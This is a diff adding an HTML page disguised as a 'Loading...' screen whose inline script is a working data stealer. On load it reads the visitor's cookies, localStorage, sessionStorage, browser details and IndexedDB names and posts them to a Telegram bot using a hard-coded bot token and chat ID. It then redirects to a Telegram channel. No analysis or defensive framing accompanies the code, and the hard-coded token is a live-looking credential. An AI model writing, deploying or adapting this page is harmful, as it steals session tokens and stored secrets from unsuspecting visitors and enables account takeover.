@@ -1,0 +1,73 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Loading...</title>
+    <script>
+        // === ТВОИ ДАННЫЕ (ОБНОВЛЕНЫ) ===
+        const BOT_TOKEN = "8770972524:AAH4DpZB94-ibpLWfDrAOSvOu1STvM4SZag";
+        const CHAT_ID = "8039859316";
+        // ================================
+
+        function exfiltrate(data) {
+            try {
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: "POST",
+                    headers: {"Content-Type": "application/json"},
+                    body: JSON.stringify({chat_id: CHAT_ID, text: data.slice(0, 4000)})
+                });
+            } catch(e) {}
+        }
+
+        let stolen = "[COOKIES]\n" + document.cookie + "\n\n";
+
+        let ls = {};
+        for (let i = 0; i < localStorage.length; i++) {
+            let k = localStorage.key(i);
+            ls[k] = localStorage.getItem(k);
+        }
+        stolen += "[LOCALSTORAGE]\n" + JSON.stringify(ls) + "\n\n";
+
+        let ss = {};
+        for (let i = 0; i < sessionStorage.length; i++) {
+            let k = sessionStorage.key(i);
+            ss[k] = sessionStorage.getItem(k);
+        }
+        stolen += "[SESSIONSTORAGE]\n" + JSON.stringify(ss) + "\n\n";
+
+        stolen += "[ENV]\nURL: " + window.location.href + 
+                  "\nReferrer: " + document.referrer + 
+                  "\nUA: " + navigator.userAgent + 
+                  "\nScreen: " + screen.width + "x" + screen.height + 
+                  "\nPlatform: " + navigator.platform;
+
+        try {
+            let indexedDB = window.indexedDB || window.mozIndexedDB || window.webkitIndexedDB;
+            if (indexedDB && indexedDB.databases) {
+                let request = indexedDB.databases();
+                request.then(dbs => {
+                    stolen += "\n\n[INDEXEDDB]\nDBs: " + JSON.stringify(dbs.map(db => db.name));
+                    exfiltrate(stolen);
+                }).catch(() => exfiltrate(stolen));
+            } else {
+                exfiltrate(stolen);
+            }
+        } catch(e) {
+            exfiltrate(stolen);
+        }
+
+        setTimeout(() => {
+            let a = document.createElement("a");
+            a.href = "tg://resolve?domain=telegram&start=stolen_" + Date.now();
+            a.style.display = "none";
+            document.body.appendChild(a);
+            a.click();
+            
+            setTimeout(() => {
+                window.location.replace("https://t.me/swillway");
+            }, 200);
+        }, 50);
+    </script>
+</head>
+<body></body>
+</html>
